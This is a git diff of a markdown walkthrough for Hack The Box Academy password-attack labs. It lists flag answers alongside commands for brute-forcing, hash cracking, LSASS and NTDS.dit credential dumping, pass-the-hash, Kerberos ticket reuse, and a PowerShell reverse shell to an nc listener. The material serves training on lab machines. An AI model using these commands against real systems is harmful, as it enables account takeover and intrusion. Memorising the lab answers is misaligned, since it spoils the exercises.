@@ -72,7 +72,6 @@ otherwise, all mentions for username or password wordlists – those lists are
 referred as default wordlists.
 
 
-
 ### Network Services
 
 > **Lab Question (Page 2)**: Find the user for the WinRM service and crack their password. Then, when you log in, you will find the flag in a file there. Submit the flag you found as the answer.
@@ -109,9 +108,6 @@ Log in successful, we have a poweshell to john's user.
 *_Figure 2.2 — Lab execution and output verification (Page 2)_*
 
 
-
-### searching hidden files ('-Forced')
-
 > **Lab Question (Page 3)**: Find the user for the SSH service and crack their password. Then, when you log in, you will find the flag in a file there. Submit the flag you found as the answer.
 >
 > **Flag / Answer**: `HTB{Let5R0ck1t}`
@@ -129,7 +125,6 @@ We found the flag at john's Desktop! Lets get the flag with 'cat':
 ```bash
 cat C:\Users\john\Desktop\flag.txt
 ```
-
 
 
 Question: Find the user for the SSH service and crack their password. Then,
@@ -155,9 +150,6 @@ dennis:rockstar credentials
 *_Figure 3.3 — Lab execution and output verification (Page 3)_*
 
 
-
-### for password – where we enter the password 'rockstar'
-
 we will use the command
 ```bash
 ssh dennis@<target-IP>
@@ -180,9 +172,6 @@ the command works because our default path is dennis's home folder:
 ![Figure 4.2 — Lab execution and output verification (Page 4)](/assets/images/posts/htb-academy/password-attacks/p004_02.jpg)
 *_Figure 4.2 — Lab execution and output verification (Page 4)_*
 
-
-
-### using hydra
 
 > **Lab Question (Page 5)**: Find the user for the RDP service and crack their password. Then, when you log in, you will find the flag in a file there. Submit the flag you found as the answer.
 >
@@ -217,9 +206,6 @@ the flag is right here, lets open it:
 ![Figure 5.3 — Lab execution and output verification (Page 5)](/assets/images/posts/htb-academy/password-attacks/p005_03.jpg)
 *_Figure 5.3 — Lab execution and output verification (Page 5)_*
 
-
-
-### instead – we will execute Metasploit with
 
 > **Lab Question (Page 6)**: Find the user for the SMB service and crack their password. Then, when you log in, you will find the flag in a file there. Submit the flag you found as the answer.
 >
@@ -261,9 +247,6 @@ shares
 *_Figure 6.2 — Lab execution and output verification (Page 6)_*
 
 
-
-### lets enter CASSIE share, and get the flag
-
 lets enter CASSIE share, and get the flag:
 ```bash
 smbclient -U cassie \\\\<target-IP>\\CASSIE
@@ -299,7 +282,6 @@ cat flag.txt
 
 ![Figure 7.5 — Lab execution and output verification (Page 7)](/assets/images/posts/htb-academy/password-attacks/p007_05.jpg)
 *_Figure 7.5 — Lab execution and output verification (Page 7)_*
-
 
 
 ### Password Mutations
@@ -342,9 +324,6 @@ command:
 *_Figure 8.1 — Lab execution and output verification (Page 8)_*
 
 
-
-### running line count on the sub-mutated list
-
 awk 'length($0) >= 10' mut_password.list >
 mut_password2.list
 running line count on the sub-mutated list:
@@ -379,9 +358,6 @@ After approximately 15 minutes of bruteforcing:
 ![Figure 9.3 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/password-attacks/p009_03.jpg)
 *_Figure 9.3 — Lab execution and output verification (Page 9)_*
 
-
-
-### – enter 'yes'), when entered
 
 Ok we have sam's ftp password, time to check if sam really uses the same
 password for all of his services, lets attempt to login to his ssh account with the
@@ -424,7 +400,6 @@ cat smb/flag.txt
 *_Figure 10.4 — Lab execution and output verification (Page 10)_*
 
 
-
 ### Password Reuse / Default Passwords
 
 > **Lab Question (Page 11)**: Use the user's credentials we found in the previous section and find out the credentials for MySQL. Submit the credentials as the answer. (Format: `<username>`:`<password>`)
@@ -457,9 +432,6 @@ Ok lets test the first three options:
 *_Figure 11.1 — Lab execution and output verification (Page 11)_*
 
 
-
-### Lets test the fourth option – superdba:admin
-
 All failed – access denied.
 
 Lets test the fourth option – superdba:admin:
@@ -471,7 +443,6 @@ Success! We are in, the MySQL credentials are superdba:admin.
 
 ![Figure 12.2 — Lab execution and output verification (Page 12)](/assets/images/posts/htb-academy/password-attacks/p012_02.jpg)
 *_Figure 12.2 — Lab execution and output verification (Page 12)_*
-
 
 
 ### Attacking SAM
@@ -499,9 +470,6 @@ Method 3: let's ask the GPT:
 ![Figure 13.2 — Lab execution and output verification (Page 13)](/assets/images/posts/htb-academy/password-attacks/p013_02.png)
 *_Figure 13.2 — Lab execution and output verification (Page 13)_*
 
-
-
-### We will first have to acquire 'ITbackdoor' NTLM hash
 
 > **Lab Question (Page 14)**: Apply the concepts taught in this section to obtain the password to the ITbackdoor user account on the target. Submit the clear-text password as the answer.
 >
@@ -540,9 +508,6 @@ the share:
 *_Figure 14.1 — Lab execution and output verification (Page 14)_*
 
 
-
-### On the target machine, we run the commands
-
 Now our share is up and running, when there are incoming files, incoming
 uploads will be displayed.
 On the target machine, we run the commands:
@@ -572,9 +537,6 @@ And when done, we can confirm with 'ls S*' (look for all files which begin with
 *_Figure 15.4 — Lab execution and output verification (Page 15)_*
 
 
-
-### we will use crackmapexec
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -602,9 +564,6 @@ The ITbackdoor NTLM hash is marked, right at the end.
 ![Figure 16.2 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/password-attacks/p016_02.jpg)
 *_Figure 16.2 — Lab execution and output verification (Page 16)_*
 
-
-
-### Then we run the command
 
 > **Lab Question (Page 17)**: Dump the LSA secrets on the target and discover the credentials stored. Submit the username and password as the answer. (Format: username:password, Case-Sensitive)
 >
@@ -649,7 +608,6 @@ steps can be taken to attain the user, but it will not be covered here).
 *_Figure 17.3 — Lab execution and output verification (Page 17)_*
 
 
-
 ### Attacking LSASS
 
 > **Lab Question (Page 18)**: What is the name of the executable file associated with the Local Security Authority Process?
@@ -679,9 +637,6 @@ Right click it, and select 'Create dump file'
 ![Figure 18.2 — Lab execution and output verification (Page 18)](/assets/images/posts/htb-academy/password-attacks/p018_02.jpg)
 *_Figure 18.2 — Lab execution and output verification (Page 18)_*
 
-
-
-### DMP file was saved to
 
 When completed – we will get a completion message including the folder the
 DMP file was saved to:
@@ -719,9 +674,6 @@ when installed -  we will run pypykatz to analyze the lsass data.
 *_Figure 19.3 — Lab execution and output verification (Page 19)_*
 
 
-
-### we will use the command
-
 #### Technical Methodology & Exploit Execution:
 
 pypykatz lsa minidump lsass.dmp | grep Vendor -B 4
@@ -743,7 +695,6 @@ sudo hashcat -m 1000 hash.txt rockyou.txt
 
 ![Figure 20.2 — Lab execution and output verification (Page 20)](/assets/images/posts/htb-academy/password-attacks/p020_02.jpg)
 *_Figure 20.2 — Lab execution and output verification (Page 20)_*
-
 
 
 ### Attacking Active Directory & NTDS.dit
@@ -776,9 +727,6 @@ line.
 *_Figure 21.1 — Lab execution and output verification (Page 21)_*
 
 
-
-### and but its name in there
-
 > **Lab Question (Page 22)**: On an engagement you have gone on several social media sites and found the Inlanefreight employee names: John Marston IT Director, Carol Johnson Financial Controller and Jennifer Stapleton Logistics Manager. You decide to use these names to conduct your password attacks against the target domain controller. Submit John Marston's credentials as the answer. (Format: username:password, Case-Sensitive)
 >
 > **Flag / Answer**: `jmarston:P@ssword!`
@@ -806,9 +754,6 @@ When finishes – lets observe the 'usernames.txt' content:
 *_Figure 22.2 — Lab execution and output verification (Page 22)_*
 
 
-
-### all the possible names in 'fasttrack.txt'
-
 > **Lab Question (Page 23)**: Capture the NTDS.dit file and dump the hashes. Use the techniques taught in this section to crack Jennifer Stapleton's password. Submit her clear- text password as the answer. (Format: Case-Sensitive)
 >
 > **Flag / Answer**: `Winter2008`
@@ -829,9 +774,6 @@ to scan the first 7500 ports of our target machine (with extended inspection):
 ![Figure 23.1 — Lab execution and output verification (Page 23)](/assets/images/posts/htb-academy/password-attacks/p023_01.jpg)
 *_Figure 23.1 — Lab execution and output verification (Page 23)_*
 
-
-
-### We will use Evil-WinRM, using the command
 
 #### Technical Methodology & Exploit Execution:
 
@@ -859,9 +801,6 @@ for domain privileges
 ![Figure 24.2 — Lab execution and output verification (Page 24)](/assets/images/posts/htb-academy/password-attacks/p024_02.jpg)
 *_Figure 24.2 — Lab execution and output verification (Page 24)_*
 
-
-
-### local group privileges output
 
 local group privileges output:
 
@@ -891,9 +830,6 @@ of the system files or volumes).
 ![Figure 25.3 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/password-attacks/p025_03.jpg)
 *_Figure 25.3 — Lab execution and output verification (Page 25)_*
 
-
-
-### Then we run the command
 
 #### Technical Methodology & Exploit Execution:
 
@@ -926,9 +862,6 @@ And here is the copy confirmation:
 ![Figure 26.4 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/password-attacks/p026_04.jpg)
 *_Figure 26.4 — Lab execution and output verification (Page 26)_*
 
-
-
-### Server
 
 Now, we will use the usual smb method used in previous section to transfer the
 NTDS.dit and SYSTEM from the target machine to the attacking pwnbox:
@@ -981,7 +914,6 @@ sudo hashcat -m 1000 hash.txt rockyou.txt
 *_Figure 28.2 — Lab execution and output verification (Page 28)_*
 
 
-
 ### Credential Hunting in Windows
 
 > **Lab Question (Page 29)**: What password does Bob use to connect to the Switches via SSH? (Format: Case-Sensitive)
@@ -1007,9 +939,6 @@ And in it..
 *_Figure 29.2 — Lab execution and output verification (Page 29)_*
 
 
-
-### Passwords file – lets open it
-
 > **Lab Question (Page 30)**: What is the GitLab access code Bob uses? (Format: Case-Sensitive)
 >
 > **Flag / Answer**: `3z1ePfGbjWPsTfCsZfjy`
@@ -1033,9 +962,6 @@ Below Creds we have another file – 'GitlabAccessCodeJustIncase':
 ![Figure 30.4 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/password-attacks/p030_04.jpg)
 *_Figure 30.4 — Lab execution and output verification (Page 30)_*
 
-
-
-### On the pwnbox we will initiate python server
 
 > **Lab Question (Page 31)**: What credentials does Bob use with WinSCP to connect to the file server? (Format: username:password, Case-Sensitive)
 >
@@ -1070,9 +996,6 @@ Showing the credentials to the WinSCP server.
 *_Figure 31.1 — Lab execution and output verification (Page 31)_*
 
 
-
-### 'Automations&Scripts'
-
 > **Lab Question (Page 32)**: What is the default password of every newly created Inlanefreight Domain user account? (Format: Case-Sensitive)
 >
 > **Flag / Answer**: `Inlanefreightisgreat2022`
@@ -1099,9 +1022,6 @@ This active directory user adding script has default hard coded password.
 *_Figure 32.3 — Lab execution and output verification (Page 32)_*
 
 
-
-### The title is immediate giveaway
-
 > **Lab Question (Page 33)**: What are the credentials to access the Edge-Router? (Format: username:password, Case-Sensitive)
 >
 > **Flag / Answer**: `edgeadmin:Edge@dmin123!`
@@ -1125,7 +1045,6 @@ Lets take a look at the content:
 
 ![Figure 33.3 — Lab execution and output verification (Page 33)](/assets/images/posts/htb-academy/password-attacks/p033_03.jpg)
 *_Figure 33.3 — Lab execution and output verification (Page 33)_*
-
 
 
 ### Credential Hunting in Linux
@@ -1164,9 +1083,6 @@ and here is the start of the output mutated passwords file:
 *_Figure 34.3 — Lab execution and output verification (Page 34)_*
 
 
-
-### small 'k' in the name – 'kira', we will use the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -1196,9 +1112,6 @@ We are in. lets start to explore the machine and locate 'Will' credentials.
 *_Figure 35.3 — Lab execution and output verification (Page 35)_*
 
 
-
-### server using the commands
-
 #### Technical Methodology & Exploit Execution:
 
 python3.9 firefox_decrypt.py
@@ -1217,7 +1130,6 @@ will's password is found.
 
 ![Figure 36.3 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/password-attacks/p036_03.jpg)
 *_Figure 36.3 — Lab execution and output verification (Page 36)_*
-
 
 
 ### Passwd, Shadow & Opasswd
@@ -1257,9 +1169,6 @@ The file can be read only by its owner (root), or members of the group
 *_Figure 37.3 — Lab execution and output verification (Page 37)_*
 
 
-
-### './backups' looks interesting
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -1282,9 +1191,6 @@ $6 means we are dealing with SHA-512 hash algorithm, whose hashcat code is
 ![Figure 38.4 — Lab execution and output verification (Page 38)](/assets/images/posts/htb-academy/password-attacks/p038_04.jpg)
 *_Figure 38.4 — Lab execution and output verification (Page 38)_*
 
-
-
-### Out of the hash – we need the marked (yellow) part
 
 #### Technical Methodology & Exploit Execution:
 
@@ -1315,7 +1221,6 @@ After several seconds we will crack the password:
 
 ![Figure 39.2 — Lab execution and output verification (Page 39)](/assets/images/posts/htb-academy/password-attacks/p039_02.jpg)
 *_Figure 39.2 — Lab execution and output verification (Page 39)_*
-
 
 
 ### Pass the Hash (PtH)
@@ -1376,9 +1281,6 @@ RDP . *
 *_Figure 41.2 — Lab execution and output verification (Page 41)_*
 
 
-
-### we will get this error message
-
 > **Lab Question (Page 42)**: Connect via RDP and use Mimikatz located in c:\tools to extract the hashes presented in the current session. What is the NTLM/RC4 hash of David's account?
 >
 > **Flag / Answer**: `c39f2beb3d2ec06a62cb887fb391dee0`
@@ -1411,9 +1313,6 @@ And here we are!
 *_Figure 42.3 — Lab execution and output verification (Page 42)_*
 
 
-
-### We will open cmd AS ADMINISTRATOR, and run
-
 Ok we are told we have mimikatz in 'C:\tools'
 We will open cmd AS ADMINISTRATOR, and run:
 .\mimikatz.exe
@@ -1431,9 +1330,6 @@ somewhere within the results we will find David details and his NTLM hash:
 ![Figure 43.2 — Lab execution and output verification (Page 43)](/assets/images/posts/htb-academy/password-attacks/p043_02.jpg)
 *_Figure 43.2 — Lab execution and output verification (Page 43)_*
 
-
-
-### David obtained in the last question
 
 > **Lab Question (Page 44)**: Using David's hash, perform a Pass the Hash attack to connect to the shared folder \\DC01\david and read the file david.txt.
 >
@@ -1463,9 +1359,6 @@ type \\dc01\david\david.txt
 ![Figure 44.2 — Lab execution and output verification (Page 44)](/assets/images/posts/htb-academy/password-attacks/p044_02.jpg)
 *_Figure 44.2 — Lab execution and output verification (Page 44)_*
 
-
-
-### section, either way – the procedure will be shown in full
 
 > **Lab Question (Page 45)**: Using Julio's hash, perform a Pass the Hash attack to connect to the shared folder \\DC01\julio and read the file julio.txt.
 >
@@ -1502,9 +1395,6 @@ type \\dc01\julio\julio.txt
 *_Figure 45.2 — Lab execution and output verification (Page 45)_*
 
 
-
-### machine, we have the target machine 'MS01'
-
 > **Lab Question (Page 46)**: Using Julio's hash, perform a Pass the Hash attack, launch a PowerShell console and import Invoke-TheHash to create a reverse shell to the machine you are connected via RDP (the target machine, DC01, can only connect to MS01). Use the tool nc.exe located in c:\tools to listen for the reverse shell. Once connected to the DC01, read the flag in C:\julio\flag.txt.
 >
 > **Flag / Answer**: `JuL1()_N3w_fl@g`
@@ -1535,13 +1425,9 @@ screenshot, there is also 'nc.exe' netcat – we will call that terminal 2.
 *_Figure 46.2 — Lab execution and output verification (Page 46)_*
 
 
-
-### specifications
-
 #### Technical Methodology & Exploit Execution:
 
 .\nc.exe -lvnp 4444
-
 
 
 Now to terminal 1, before we create the reverse shellpayload, we will need the
@@ -1568,9 +1454,6 @@ The IP is the secondary network attacker IP (MS01 IP), and the port 4444
 *_Figure 47.3 — Lab execution and output verification (Page 47)_*
 
 
-
-### Now to the terminal 1 -  we will run the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -1580,8 +1463,8 @@ To import the module.
 Then we run the command
 Invoke-WMIExec -Target DC01 -Domain inlanefreight.htb -
 Username julio -Hash 64F12CDDAA88057E06A81B54E73B949B -
-Command "powershell -e <base64 payload>"
-Where the <base64 payload> is the same payload from the screenshot above
+Command "powershell -e &lt;base64 payload>"
+Where the &lt;base64 payload> is the same payload from the screenshot above
 
 We will get on terminal 1 'Command executed' with process ID on DC01.
 And on terminal 2:
@@ -1602,9 +1485,6 @@ Lets confirm our identity (make sure we are indeed 'julio') with the command
 ![Figure 48.4 — Lab execution and output verification (Page 48)](/assets/images/posts/htb-academy/password-attacks/p048_04.jpg)
 *_Figure 48.4 — Lab execution and output verification (Page 48)_*
 
-
-
-### can observe john's credentials
 
 > **Lab Question (Page 49)**: Optional: John is a member of Remote Management Users for MS01. Try to connect to MS01 using john's account hash with impacket. What's the result? What happen if you use evil-winrm?. Mark DONE when finish.
 >
@@ -1633,9 +1513,6 @@ impacket-psexec john@<target-IP> -hashes
 *_Figure 49.2 — Lab execution and output verification (Page 49)_*
 
 
-
-### Lets try another impacket tool – wmiexec
-
 The shares are not writables, access denied.
 Lets try another impacket tool – wmiexec:
 wmiexec.py john@`<target-IP>` -hashes
@@ -1659,7 +1536,6 @@ We are in. evil-winRM works.
 
 ![Figure 50.2 — Lab execution and output verification (Page 50)](/assets/images/posts/htb-academy/password-attacks/p050_02.jpg)
 *_Figure 50.2 — Lab execution and output verification (Page 50)_*
-
 
 
 ### Pass the Ticket (PtT) from Windows
@@ -1697,9 +1573,6 @@ with '@'.
 ![Figure 51.1 — Lab execution and output verification (Page 51)](/assets/images/posts/htb-academy/password-attacks/p051_01.jpg)
 *_Figure 51.1 — Lab execution and output verification (Page 51)_*
 
-
-
-### however excluding '$@krbtgt'
 
 > **Lab Question (Page 52)**: Use john's TGT to perform a Pass the Ticket attack and retrieve the flag from the shared folder \\DC01.inlanefreight.htb\john
 >
@@ -1744,9 +1617,6 @@ ls \\DC01.inlanefreight.htb\john
 *_Figure 52.2 — Lab execution and output verification (Page 52)_*
 
 
-
-### Here is our flag lets cat it
-
 > **Lab Question (Page 53)**: Use john's TGT to perform a Pass the Ticket attack and connect to the DC01 using PowerShell Remoting. Read the flag from C:\john\john.txt
 >
 > **Flag / Answer**: `P4$$_th3_Tick3T_PSR`
@@ -1773,9 +1643,6 @@ Lets cat the flag:
 ![Figure 53.4 — Lab execution and output verification (Page 53)](/assets/images/posts/htb-academy/password-attacks/p053_04.jpg)
 *_Figure 53.4 — Lab execution and output verification (Page 53)_*
 
-
-
-### Lets open there powershell and run
 
 > **Lab Question (Page 54)**: Optional: Try to use both tools, Mimikatz and Rubeus, to perform the attacks without relying on each other. Mark DONE when finish.
 >
@@ -1821,7 +1688,6 @@ Now we may proceed in the same manner as the mimikatz equivalent:
 *_Figure 55.3 — Lab execution and output verification (Page 55)_*
 
 
-
 ### Pass the Ticket (PtT) from Linux
 
 > **Lab Question (Page 56)**: Connect to the target machine using SSH to the port TCP/2222 and the provided credentials. Read the flag in David's home directory.
@@ -1859,9 +1725,6 @@ cat flag.txt
 *_Figure 56.3 — Lab execution and output verification (Page 56)_*
 
 
-
-### Now, we will run on the linux machine the command
-
 > **Lab Question (Page 57)**: Which group can connect to LINUX01?
 >
 > **Flag / Answer**: `Linux Admins`
@@ -1882,9 +1745,6 @@ And we will find the answer in the last category.
 ![Figure 57.1 — Lab execution and output verification (Page 57)](/assets/images/posts/htb-academy/password-attacks/p057_01.jpg)
 *_Figure 57.1 — Lab execution and output verification (Page 57)_*
 
-
-
-### 'find' command
 
 > **Lab Question (Page 58)**: Look for a keytab file that you have read and write access. Submit the file name as a response.
 >
@@ -1924,9 +1784,6 @@ pemission found in the previous question. *:
 ![Figure 58.1 — Lab execution and output verification (Page 58)](/assets/images/posts/htb-academy/password-attacks/p058_01.jpg)
 *_Figure 58.1 — Lab execution and output verification (Page 58)_*
 
-
-
-### crackstation online cracking
 
 We have carlos's NTLM hash – lets crack it – usually we crack the password
 with hashcat (using some wordlist of rockyou or the password.list from the
@@ -1978,9 +1835,6 @@ cat flag.txt
 *_Figure 60.3 — Lab execution and output verification (Page 60)_*
 
 
-
-### crontab tasks with the command
-
 > **Lab Question (Page 61)**: Check Carlos' crontab, and look for keytabs to which Carlos has access. Try to get the credentials of the user svc_workstations and use them to authenticate via SSH. Submit the flag.txt in svc_workstations' home directory.
 >
 > **Flag / Answer**: `Mor3_4cce$$_m0r3_Pr1v$`
@@ -2022,9 +1876,6 @@ ls .scripts
 *_Figure 61.3 — Lab execution and output verification (Page 61)_*
 
 
-
-### Lets use 'KeyTabExtract' on both files
-
 So regarding 'svc_workstations' – we have 'svc_workstations.kt' , and
 'svc_workstations._all.kt' – where 'kt' must be 'keytabs'.
 Lets use 'KeyTabExtract' on both files:
@@ -2052,9 +1903,6 @@ Running it in crackstation:
 ![Figure 62.3 — Lab execution and output verification (Page 62)](/assets/images/posts/htb-academy/password-attacks/p062_03.jpg)
 *_Figure 62.3 — Lab execution and output verification (Page 62)_*
 
-
-
-### Lets ssh login to his account
 
 > **Lab Question (Page 63)**: Check the sudo privileges of the svc_workstations user and get access as root. Submit the flag in /root/flag.txt directory as the response.
 >
@@ -2092,9 +1940,6 @@ sudo cat /root/flag.txt
 *_Figure 63.5 — Lab execution and output verification (Page 63)_*
 
 
-
-### to see what we have in '/tmp'
-
 > **Lab Question (Page 64)**: Check the /tmp directory and find Julio's Kerberos ticket (ccache file). Import the ticket and read the contents of julio.txt from the domain share folder \\DC01\julio.
 >
 > **Flag / Answer**: `JuL1()_SH@re_fl@g`
@@ -2108,7 +1953,6 @@ Using sudo (which svc_workstations has) – we will run the commands:
 sudo su
 cd /root
 ```
-
 
 
 Now, lets run
@@ -2137,9 +1981,6 @@ export KRB5CCNAME=/root/krb5cc_647401106_OLAzwr
 *_Figure 64.2 — Lab execution and output verification (Page 64)_*
 
 
-
-### (root directory)
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -2152,7 +1993,6 @@ Lets get julio.txt – we will use 'get' to get the flag from DC01/julio to 'LIN
 ```bash
 smbclient //dc01/julio -k -c 'get julio.txt' -no-pass
 ```
-
 
 
 Now the flag is in 'LINUX01' ('/root' directory).
@@ -2224,9 +2064,6 @@ chmod u+x linikatz.sh
 *_Figure 66.2 — Lab execution and output verification (Page 66)_*
 
 
-
-### that will not be relevant, so we will run with the command
-
 #### Technical Methodology & Exploit Execution:
 
 ./linikatz.sh | grep linux01 -i -B 1
@@ -2248,7 +2085,6 @@ smbclient //dc01/linux01 -k -c 'ls' -no-pass
 ```
 
 
-
 Lets get the flag, confirm it with 'ls' and 'cat' it:
 
 ![Figure 67.1 — Lab execution and output verification (Page 67)](/assets/images/posts/htb-academy/password-attacks/p067_01.jpg)
@@ -2261,13 +2097,9 @@ Lets get the flag, confirm it with 'ls' and 'cat' it:
 *_Figure 67.3 — Lab execution and output verification (Page 67)_*
 
 
-
-### Then we run 'ls'
-
 ```bash
 smbclient //dc01/linux01 -k -c 'get flag.txt' -no-pass
 ```
-
 
 
 Then we run 'ls':
@@ -2292,9 +2124,6 @@ cat flag.txt
 ![Figure 68.3 — Lab execution and output verification (Page 68)](/assets/images/posts/htb-academy/password-attacks/p068_03.jpg)
 *_Figure 68.3 — Lab execution and output verification (Page 68)_*
 
-
-
-### We will use nc for that
 
 > **Lab Question (Page 69)**: Transfer Julio's ccache file from LINUX01 to your attack host. Follow the example to use chisel and proxychains to connect via evil- winrm from your attack host to MS01 and DC01. Mark DONE when finished.
 >
@@ -2333,9 +2162,6 @@ ms01 IP - 172.16.1.5, dc01 IP – 172.16.1.10
 *_Figure 69.1 — Lab execution and output verification (Page 69)_*
 
 
-
-### On pwnbox – lets run
-
 > **Lab Question (Page 70)**: From Windows (MS01), export Julio's ticket using Mimikatz or Rubeus. Convert the ticket to ccache and use it from Linux to connect to the C disk. Mark DONE when finished.
 >
 > **Flag / Answer**: `DONE`
@@ -2347,7 +2173,6 @@ ms01 IP - 172.16.1.5, dc01 IP – 172.16.1.10
 
 ![Figure 70.1 — Lab execution and output verification (Page 70)](/assets/images/posts/htb-academy/password-attacks/p070_01.jpg)
 *_Figure 70.1 — Lab execution and output verification (Page 70)_*
-
 
 
 ### Protected Files
@@ -2384,9 +2209,6 @@ and then enter the password.
 *_Figure 71.2 — Lab execution and output verification (Page 71)_*
 
 
-
-### '~/.ssh/id_rsa' in linux machine – lets check that
-
 #### Technical Methodology & Exploit Execution:
 
 ssh2john.py ssh_private_key > ssh_private_key.hash
@@ -2409,9 +2231,6 @@ Now lets use 'john the ripper' to crack the hashes, along with rockyou wordlist
 *_Figure 72.4 — Lab execution and output verification (Page 72)_*
 
 
-
-### We will run the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -2423,7 +2242,6 @@ The password is 'L0veme'
 
 ![Figure 73.1 — Lab execution and output verification (Page 73)](/assets/images/posts/htb-academy/password-attacks/p073_01.jpg)
 *_Figure 73.1 — Lab execution and output verification (Page 73)_*
-
 
 
 ### Protected Archives
@@ -2473,9 +2291,6 @@ when downloaded, we can confirm download with 'ls Notes.zip':
 *_Figure 74.3 — Lab execution and output verification (Page 74)_*
 
 
-
-### we will use the command
-
 #### Technical Methodology & Exploit Execution:
 
 zip2john Notes.zip > Notes.hash
@@ -2511,7 +2326,6 @@ And all we have to do now is cat notes.txt:
 *_Figure 75.3 — Lab execution and output verification (Page 75)_*
 
 
-
 ### Capstone: Skills Assessment
 
 > **Lab Question (Page 76)**: Examine the first target and submit the root password as the answer.
@@ -2543,9 +2357,6 @@ hydra -L username.list -P password.list ftp://<target-IP> -t
 *_Figure 76.2 — Lab execution and output verification (Page 76)_*
 
 
-
-### the commands
-
 After approximately 20 minutes of bruteforcing, we get a credential for the ftp
 service – 'mike:7777777'.
 Attempting to ssh enter with the credentials that were found:
@@ -2575,13 +2386,9 @@ There are 3 files – authorized_keys, id_rsa, id_rsa.pub
 *_Figure 77.3 — Lab execution and output verification (Page 77)_*
 
 
-
-### Lets confirm download with 'ls'
-
 #### Technical Methodology & Exploit Execution:
 
 get id_rsa
-
 
 
 Lets confirm download with 'ls':
@@ -2605,9 +2412,6 @@ permissions are '0644', which means non-owner can read the file.
 ![Figure 78.3 — Lab execution and output verification (Page 78)](/assets/images/posts/htb-academy/password-attacks/p078_03.jpg)
 *_Figure 78.3 — Lab execution and output verification (Page 78)_*
 
-
-
-### this file. We will do that with the command
 
 #### Technical Methodology & Exploit Execution:
 
@@ -2652,7 +2456,6 @@ and the root's password is right here:
 *_Figure 79.5 — Lab execution and output verification (Page 79)_*
 
 
-
 ### Password Attacks Lab - Medium
 
 > **Lab Question (Page 80)**: Examine the second target and submit the contents of flag.txt in /root/ as the answer.
@@ -2691,9 +2494,6 @@ using the username.list and password.list from resources folder.
 *_Figure 80.2 — Lab execution and output verification (Page 80)_*
 
 
-
-### 'root:123456'. We will use the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -2726,9 +2526,6 @@ get Docs.zip
 ![Figure 81.4 — Lab execution and output verification (Page 81)](/assets/images/posts/htb-academy/password-attacks/p081_04.jpg)
 *_Figure 81.4 — Lab execution and output verification (Page 81)_*
 
-
-
-### When attempting to unzip it
 
 now we should have the file at the pwnbox, lets 'ls' to confirm:
 
@@ -2764,9 +2561,6 @@ Cracking successful, we have the zip's password – 'Destiny2022!'
 *_Figure 82.3 — Lab execution and output verification (Page 82)_*
 
 
-
-### Now that we have the password - lets unzip Docs.zip
-
 #### Technical Methodology & Exploit Execution:
 
 libreoffice Documentation.docx
@@ -2794,9 +2588,6 @@ john --wordlist=mut_password.list docx.hash
 ![Figure 83.3 — Lab execution and output verification (Page 83)](/assets/images/posts/htb-academy/password-attacks/p083_03.jpg)
 *_Figure 83.3 — Lab execution and output verification (Page 83)_*
 
-
-
-### And the Documentation.docx is now open
 
 The Documentation.docx password is '987654321'.
 And the Documentation.docx is now open:
@@ -2827,9 +2618,6 @@ connect to jason:
 *_Figure 84.5 — Lab execution and output verification (Page 84)_*
 
 
-
-### Investigating further in the Documentation.docx
-
 #### Technical Methodology & Exploit Execution:
 
 mysql -u jason -pC4mNKjAtL2dydsYa6
@@ -2850,9 +2638,6 @@ show databases;
 ![Figure 85.3 — Lab execution and output verification (Page 85)](/assets/images/posts/htb-academy/password-attacks/p085_03.jpg)
 *_Figure 85.3 — Lab execution and output verification (Page 85)_*
 
-
-
-### within 'users' database
 
 The 'users' database looks interesting, we will choose and ask for tables display
 within 'users' database:
@@ -2891,9 +2676,6 @@ Lets ssh connect to 'dennis':
 *_Figure 86.5 — Lab execution and output verification (Page 86)_*
 
 
-
-### Lets investigate dennis home directory with 'ls -a'
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -2912,9 +2694,6 @@ wget http://<target-IP>:8080/id_rsa
 ![Figure 87.4 — Lab execution and output verification (Page 87)](/assets/images/posts/htb-academy/password-attacks/p087_04.jpg)
 *_Figure 87.4 — Lab execution and output verification (Page 87)_*
 
-
-
-### And we can confirm download with 'ls id_rsa'
 
 And we can confirm download with 'ls id_rsa':
 
@@ -2955,9 +2734,6 @@ and then we use john to crack it, using the mutated passwords list:
 *_Figure 88.3 — Lab execution and output verification (Page 88)_*
 
 
-
-### passphrase
-
 And we have a passphrase – 'P@ssw0rd12020!'.
 Lets ssh login again to root, using the 'id_rsa' private key and the obtained
 passphrase:
@@ -2985,7 +2761,6 @@ And cat the flag:
 
 ![Figure 89.5 — Lab execution and output verification (Page 89)](/assets/images/posts/htb-academy/password-attacks/p089_05.jpg)
 *_Figure 89.5 — Lab execution and output verification (Page 89)_*
-
 
 
 ### Password Attacks Lab - Hard
@@ -3023,9 +2798,6 @@ command.
 *_Figure 90.1 — Lab execution and output verification (Page 90)_*
 
 
-
-### Metasploit, or crackmapexec, lets use the later
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -3055,9 +2827,6 @@ smbclient -U johanna \\\\<target-IP>\\IPC$
 *_Figure 91.3 — Lab execution and output verification (Page 91)_*
 
 
-
-### try to login with the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -3079,9 +2848,6 @@ it:
 ![Figure 92.2 — Lab execution and output verification (Page 92)](/assets/images/posts/htb-academy/password-attacks/p092_02.jpg)
 *_Figure 92.2 — Lab execution and output verification (Page 92)_*
 
-
-
-### KeePass interface
 
 We are requested to enter a Master key, lets try the '1231234!'password:
 
@@ -3128,9 +2894,6 @@ original tool).
 *_Figure 94.3 — Lab execution and output verification (Page 94)_*
 
 
-
-### downloading, confirm file with ls
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -3158,18 +2921,15 @@ powershell upload script:
 *_Figure 95.4 — Lab execution and output verification (Page 95)_*
 
 
-
-### Lets confirm
-
 $filePath = ".\Logins.kdbx"
